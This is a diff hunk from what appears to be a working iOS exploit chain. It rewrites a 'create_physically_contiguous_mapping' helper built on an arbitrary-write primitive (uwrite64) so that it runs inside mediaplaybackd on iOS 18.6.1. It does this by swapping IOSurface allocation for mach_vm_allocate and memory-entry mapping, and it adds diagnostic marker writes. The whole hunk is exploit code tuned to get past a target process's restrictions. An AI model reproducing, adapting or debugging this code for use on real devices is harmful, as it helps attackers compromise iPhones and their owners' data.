@@ -695,39 +695,29 @@
   }
   function create_physically_contiguous_mapping(port, address, size) {
     uwrite64(_marker_surface + 0x3F08n, 0x43504d3031000000n); // "CPM01\0\0\0"
-    let dict = CFDictionaryCreateMutable(kCFAllocatorDefault, 0n, kCFTypeDictionaryKeyCallBacks, kCFTypeDictionaryValueCallBacks);
-    uwrite64(_marker_surface + 0x3F08n, 0x43504d3032000000n); // "CPM02\0\0\0"
-    let cf_number = CFNumberCreate(kCFAllocatorDefault, 9n, get_bigint_addr(size));
-    uwrite64(_marker_surface + 0x3F08n, 0x43504d3032610000n); // "CPM02a"
-    uwrite64(_marker_surface + 0x3F20n, size);  // DIAG: write size value for inspection
-    res = CFDictionarySetValue(dict, kIOSurfaceAllocSize, cf_number);
-    uwrite64(_marker_surface + 0x3F08n, 0x43504d3032620000n); // "CPM02b"
-    let cfstring = create_cfstring(get_cstring("PurpleGfxMem"));
-    uwrite64(_marker_surface + 0x3F08n, 0x43504d3032630000n); // "CPM02c"
-    // Skip IOSurfaceMemoryRegion "PurpleGfxMem" - not allowed in mediaplaybackd on iOS 18.6.1
-    // res = CFDictionarySetValue(dict, create_cfstring(get_cstring("IOSurfaceMemoryRegion")), cfstring);
-    uwrite64(_marker_surface + 0x3F08n, 0x43504d3033000000n); // "CPM03\0\0\0"
-    let surface = IOSurfaceCreate(dict);
-    CFRelease(dict);
-    if (surface == 0n) {
-      LOG("[-] Failed to create surface!!!");
+    // Skip IOSurfaceCreate - mediaplaybackd has no IOSurface entitlements on iOS 18.6.1
+    // Use vm_allocate + mach_make_memory_entry_64 instead (no physical contiguity guarantee)
+    let surface_mem = new_bigint();
+    let kr = mach_vm_allocate(mach_task_self(), get_bigint_addr(surface_mem), size, VM_FLAGS_ANYWHERE);
+    if (kr != KERN_SUCCESS) {
+      LOG("[-] vm_allocate failed!!!");
       exit(0n);
     }
-    let physical_mapping_address = IOSurfaceGetBaseAddress(surface);
-    LOG("[+] physical_mapping_address: " + physical_mapping_address.hex());
+    uwrite64(_marker_surface + 0x3F08n, 0x43504d3032000000n); // "CPM02\0\0\0"
     let memory_object = new_bigint();
-    let kr = mach_make_memory_entry_64(mach_task_self(), get_bigint_addr(size), physical_mapping_address, VM_PROT_DEFAULT, get_bigint_addr(memory_object), 0n);
+    kr = mach_make_memory_entry_64(mach_task_self(), get_bigint_addr(size), surface_mem, VM_PROT_DEFAULT, get_bigint_addr(memory_object), 0n);
     if (kr != KERN_SUCCESS) {
       LOG("[-] mach_make_memory_entry_64 failed!!!");
       exit(0n);
     }
+    uwrite64(_marker_surface + 0x3F08n, 0x43504d3033000000n); // "CPM03\0\0\0"
     let new_mapping_address = new_bigint();
-    kr = mach_vm_map(mach_task_self(), get_bigint_addr(new_mapping_address), size, 0n, VM_FLAGS_ANYWHERE | VM_FLAGS_RANDOM_ADDR, memory_object, 0n, 0n, VM_PROT_DEFAULT, VM_PROT_DEFAULT, VM_INHERIT_NONE);
+    kr = mach_vm_map(mach_task_self(), get_bigint_addr(new_mapping_address), size, 0n, VM_FLAGS_ANYWHERE, memory_object, 0n, 0n, VM_PROT_DEFAULT, VM_PROT_DEFAULT, VM_INHERIT_NONE);
     if (kr != KERN_SUCCESS) {
       LOG("[-] mach_vm_map failed!!!");
       exit(0n);
     }
-    CFRelease(surface);
+    uwrite64(_marker_surface + 0x3F08n, 0x43504d3034000000n); // "CPM04\0\0\0"
     uwrite64(port, memory_object);
     uwrite64(address, new_mapping_address);
   }
